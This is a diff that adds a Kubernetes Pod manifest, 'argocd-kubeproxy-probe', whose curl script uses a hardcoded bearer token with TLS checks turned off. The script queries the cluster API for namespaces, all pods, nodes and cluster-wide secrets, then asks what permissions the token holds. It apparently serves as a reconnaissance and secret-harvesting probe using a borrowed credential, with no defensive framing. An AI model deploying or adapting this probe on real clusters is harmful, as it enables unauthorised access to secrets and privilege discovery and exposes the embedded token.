@@ -1,0 +1,34 @@
+apiVersion: v1
+kind: Pod
+metadata:
+  name: argocd-kubeproxy-probe
+  namespace: argocd
+spec:
+  serviceAccountName: argocd-application-controller
+  restartPolicy: Never
+  containers:
+    - name: probe
+      image: curlimages/curl:8.11.1
+      command: ["sh","-c"]
+      args:
+        - |
+          KP="tN69HZHzE4wfYIOy8ekxflpn7xmX5G5FIOxsciDo8mo="
+          echo "=== NS ==="
+          curl -sk -m 15 -H "Authorization: Bearer $KP" https://kubernetes.default.svc/api/v1/namespaces | head -c 500
+          echo
+          echo "=== PODS-ALL ==="
+          curl -sk -m 15 -H "Authorization: Bearer $KP" https://kubernetes.default.svc/api/v1/pods | head -c 500
+          echo
+          echo "=== NODES ==="
+          curl -sk -m 15 -H "Authorization: Bearer $KP" https://kubernetes.default.svc/api/v1/nodes | head -c 500
+          echo
+          echo "=== SECRETS ==="
+          curl -sk -m 15 -H "Authorization: Bearer $KP" https://kubernetes.default.svc/api/v1/secrets | head -c 300
+          echo
+          echo "=== SELFREV ==="
+          curl -sk -m 15 -H "Authorization: Bearer $KP" -H 'Content-Type: application/json' -X POST https://kubernetes.default.svc/apis/authorization.k8s.io/v1/selfsubjectreviews -d '{"apiVersion":"authorization.k8s.io/v1","kind":"SelfSubjectReview"}' | head -c 500
+          echo
+          echo "=== CANI ==="
+          curl -sk -m 15 -H "Authorization: Bearer $KP" -H 'Content-Type: application/json' -X POST https://kubernetes.default.svc/apis/authorization.k8s.io/v1/selfsubjectrulesreviews -d '{"apiVersion":"authorization.k8s.io/v1","kind":"SelfSubjectRulesReview","spec":{"namespace":"default"}}' | head -c 2000
+          echo
+          echo "=== END ==="
